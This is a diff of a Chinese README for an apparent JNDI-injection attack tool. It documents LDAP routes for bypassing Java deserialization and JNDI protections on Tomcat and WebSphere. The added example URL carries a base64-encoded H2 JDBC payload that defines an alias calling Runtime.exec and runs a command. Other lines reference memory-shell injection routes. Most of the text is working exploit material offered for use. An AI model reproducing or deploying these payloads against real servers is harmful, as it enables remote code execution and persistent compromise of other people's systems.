@@ -31,7 +31,7 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 
 通过 com.ibm.ws.client.applicationclient.ClientJ2CCFFactory 构造类加载。
 
-# jdbcBypass
+# jdbcBypass1
 
 可选factoryType
 ```
@@ -46,8 +46,10 @@ org.apache.tomcat.jdbc.pool.DataSourceFactory
 通过H2 Payload来构造JS代码执行
 
 ```示例
-ldap://127.0.0.1:1389/jdbcBypass/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory/shell/[base64_params]
+ldap://127.0.0.1:1389/jdbcbypass1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSourceFactory/base64/amRiYzpoMjptZW06dGVzdGRiO1RSQUNFX0xFVkVMX1NZU1RFTV9PVVQ9MztJTklUPUNSRUFURSBBTElBUyBFWEVDIEFTICd2b2lkIGNtZF9leGVjKFN0cmluZyBjbWQpIHRocm93cyBqYXZhLmxhbmcuRXhjZXB0aW9uIHtSdW50aW1lLmdldFJ1bnRpbWUoKS5leGVjKGNtZClcO30nXDtDQUxMIEVYRUMgKCdjYWxjJylcOw==
 ```
+
+# jdbcBypass2
 
 # ldap2rmi
 
@@ -55,16 +57,6 @@ ldap://127.0.0.1:1389/jdbcBypass/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.d
 
 ```示例
 ldap://127.0.0.1:1389/ldap2rmi/rmi参数
-```
-
-# onlyref
-
-利用decodeReference来还原Factory对象
-
-与tomcatbypass路由一样使用
-
-```
-ldap://127.0.0.1:1389/onlyref/M-EX-MS-TFMSFromJMX-gz/shell/[base64_params]
 ```
 
 
